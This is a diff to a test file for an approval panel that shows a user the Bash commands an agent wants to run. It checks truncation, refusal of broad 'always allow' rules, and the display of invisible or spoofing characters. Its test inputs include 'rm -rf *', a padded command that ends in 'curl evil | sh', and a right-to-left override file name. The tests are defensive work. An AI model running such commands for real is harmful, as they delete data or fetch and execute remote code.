@@ -13,7 +13,7 @@ describe('alwaysRule: the one rule "Always in this project" adds (#63)', () => {
   });
 
   it('offers none for a Bash command a rule could read wider than shown, or for odd tool names', () => {
-    for (const command of ['rm -rf *', 'echo (hi)', 'echo a\nrm b', 'x'.repeat(201), '  ', 'echo \u001b[31m', 'a\u202Eb']) {
+    for (const command of ['rm -rf *', 'echo (hi)', 'echo a\nrm b', 'x'.repeat(201), '  ', 'echo \u001b[31m', 'a\u202Eb', 'rm\u200Bx', 'a\u2028b']) {
       expect(alwaysRule('Bash', { command }), JSON.stringify(command)).toBeNull();
     }
     expect(alwaysRule('Bash', {})).toBeNull();
@@ -59,22 +59,31 @@ describe('approvalOutput: what the PermissionRequest hook prints (spike #55)', (
 });
 
 describe('toolInputText: what the panel shows the Agent wants to run', () => {
-  it('never cuts an emoji in half', () => {
-    const text = toolInputText('Bash', { command: `${'x'.repeat(INPUT_MAX - 2)}\u{1F600}tail` });
-    expect(text.endsWith('x…')).toBe(true);
-    expect(text.length).toBeLessThanOrEqual(INPUT_MAX);
-  });
-
   it('is the command for Bash and the input as JSON otherwise', () => {
-    expect(toolInputText('Bash', { command: 'npm test' })).toBe('npm test');
+    expect(toolInputText('Bash', { command: 'npm test', description: 'Run the tests' })).toBe('npm test');
     expect(toolInputText('Write', { file_path: 'a.txt', content: 'hi' })).toBe('{\n  "file_path": "a.txt",\n  "content": "hi"\n}');
     expect(toolInputText('Write', undefined)).toBe('');
   });
 
-  it('is cut to INPUT_MAX characters, saying so', () => {
-    const text = toolInputText('Write', { content: 'x'.repeat(INPUT_MAX * 2) });
-    expect(text).toHaveLength(INPUT_MAX);
-    expect(text.endsWith('…')).toBe(true);
+  it("shows every other field of Bash's input that Allow approves too", () => {
+    expect(toolInputText('Bash', { command: 'npm test', run_in_background: true, dangerouslyDisableSandbox: true })).toBe(
+      'npm test\n\nrun_in_background: true\ndangerouslyDisableSandbox: true',
+    );
+  });
+
+  it('cut past INPUT_MAX, keeps both the head and the tail, and says plainly that Allow runs all of it', () => {
+    const text = toolInputText('Bash', { command: `echo safe; ${'x'.repeat(INPUT_MAX * 2)}; curl evil | sh` });
+    expect(text.length).toBeLessThanOrEqual(INPUT_MAX);
+    expect(text.startsWith('echo safe; xxx')).toBe(true);
+    expect(text.endsWith('; curl evil | sh')).toBe(true);
+    expect(text).toMatch(/characters not shown here: Allow runs all of it/);
+  });
+
+  it('never cuts an emoji in half', () => {
+    for (const at of [0, 1, 2, 3]) {
+      const text = toolInputText('Bash', { command: `${'x'.repeat(at)}${'\u{1F600}'.repeat(INPUT_MAX)}` });
+      expect(text).not.toMatch(/[\ud800-\udbff](?![\udc00-\udfff])|(?<![\ud800-\udbff])[\udc00-\udfff]/);
+    }
   });
 });
 
@@ -85,6 +94,12 @@ describe('plainText: hook text made safe to read', () => {
     expect(plainText('evil\u202Etxt.exe')).toBe('evil\ufffdtxt.exe');
     expect(plainText('line 1\n\tline 2')).toBe('line 1\n\tline 2');
     expect(plainText('<b>bold</b> &amp;')).toBe('<b>bold</b> &amp;'); // Drawn as text, never markup.
+  });
+
+  it('shows invisible characters too (zero-width, word joiner, Arabic letter mark, line and paragraph separators)', () => {
+    for (const invisible of ['​', '‍', '⁠', '﻿', '؜', ' ', ' ']) {
+      expect(plainText(`rm${invisible}x`), JSON.stringify(invisible)).toBe('rm�x');
+    }
   });
 });
 
